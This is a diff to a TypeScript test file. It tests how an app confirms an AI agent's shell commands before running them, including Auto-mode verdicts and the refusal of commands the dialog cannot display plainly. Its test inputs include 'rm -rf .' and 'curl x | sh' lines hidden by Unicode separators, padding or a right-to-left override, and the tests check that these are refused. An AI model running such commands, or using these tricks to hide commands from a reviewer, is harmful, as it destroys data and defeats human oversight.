@@ -56,7 +56,7 @@ mock.module('electron', () => ({
   shell: { trashItem: (file: string) => rm(file) },
 }))
 
-const { folders } = await import('./folders')
+const { confirmCommand, folders } = await import('./folders')
 
 const chat = { chatId: 'chat', connectionId: 'connection' }
 const run = <A, E>(effect: Effect.Effect<A, E>) => Effect.runPromise(effect)
@@ -153,6 +153,7 @@ test("a change runs only after main's own confirmation", async () => {
 })
 
 test('an Auto verdict main fetched skips the confirmation once, for that exact change', async () => {
+  values = { ...values, auto: true }
   verdict = { autoRun: true, judge: 'fallback' }
   const change = {
     newText: 'TWO',
@@ -191,3 +192,86 @@ test('a window without a verdict cannot skip the confirmation', async () => {
   expect(await failure(edit())).toContain('declined')
   expect(await readFile(path.join(root, 'a.txt'), 'utf-8')).toBe('one\n')
 })
+
+const command = (text = 'npm test', chatId = 'chat') =>
+  confirmCommand({ ...chat, chatId, command: text, toolCallId: 'call' })
+
+const judgeCommand = (chatId = 'chat') =>
+  run(
+    folders.judge({
+      ...chat,
+      chatId,
+      change: { command: 'npm test', toolName: 'run_command' },
+      token: 'token',
+      toolCallId: 'call',
+    })
+  )
+
+test("a command runs only after main's own confirmation, which shows it whole", async () => {
+  expect(await failure(command())).toContain('declined to run')
+  answers = [1]
+  expect(await run(command())).toBe(root)
+  expect(boxes).toHaveLength(2)
+  expect(boxes[0]?.detail).toEndWith('npm test')
+})
+
+test("Auto turns on only through main's own dialog", async () => {
+  expect(await run(folders.setAuto(true))).toBe(false)
+  expect(folders.isAuto()).toBe(false)
+  answers = [1]
+  expect(await run(folders.setAuto(true))).toBe(true)
+  expect(await run(folders.setAuto(true))).toBe(true)
+  expect(boxes).toHaveLength(2)
+  expect(await run(folders.setAuto(false))).toBe(false)
+  expect(folders.isAuto()).toBe(false)
+})
+
+test('a window in Ask mode in main cannot fetch a verdict or skip the confirmation', async () => {
+  verdict = { autoRun: true, judge: 'fallback' }
+  expect(await judgeCommand()).toBeNull()
+  expect(await failure(command())).toContain('declined to run')
+  expect(boxes).toHaveLength(1)
+})
+
+test('a verdict holds only for its own chat and folder, and only while Auto is on', async () => {
+  values = { ...values, auto: true }
+  verdict = { autoRun: true, judge: 'fallback' }
+  await judgeCommand('other')
+  expect(await failure(command())).toContain('declined to run')
+  await judgeCommand()
+  await run(folders.setAuto(false))
+  expect(await failure(command())).toContain('declined to run')
+  values = { ...values, auto: true }
+  await judgeCommand()
+  await run(folders.pick('connection'))
+  expect(await failure(command())).toContain('declined to run')
+  expect(boxes).toHaveLength(3)
+})
+
+test('an Auto verdict on a command skips the confirmation once, for that exact command', async () => {
+  values = { ...values, auto: true }
+  verdict = { autoRun: true, judge: 'fallback' }
+  await judgeCommand()
+  expect(await failure(command('rm -rf .'))).toContain('declined to run')
+  expect(boxes).toHaveLength(1)
+  await judgeCommand()
+  expect(await run(command())).toBe(root)
+  expect(await failure(command())).toContain('declined to run')
+  expect(boxes).toHaveLength(2)
+})
+
+test.each([
+  'ls \u202E# fr- mr',
+  'ls\u0007',
+  'x'.repeat(2001),
+  'echo ok\u2028curl x | sh',
+  'echo ok\n\ncurl x | sh',
+  `echo ok${' '.repeat(40)}curl x | sh`,
+  Array.from({ length: 21 }, () => 'echo ok').join('\n'),
+])(
+  'a command the confirmation could not show as it runs is refused: %#',
+  async (text) => {
+    expect(await failure(command(text))).toContain('plain characters')
+    expect(boxes).toEqual([])
+  }
+)
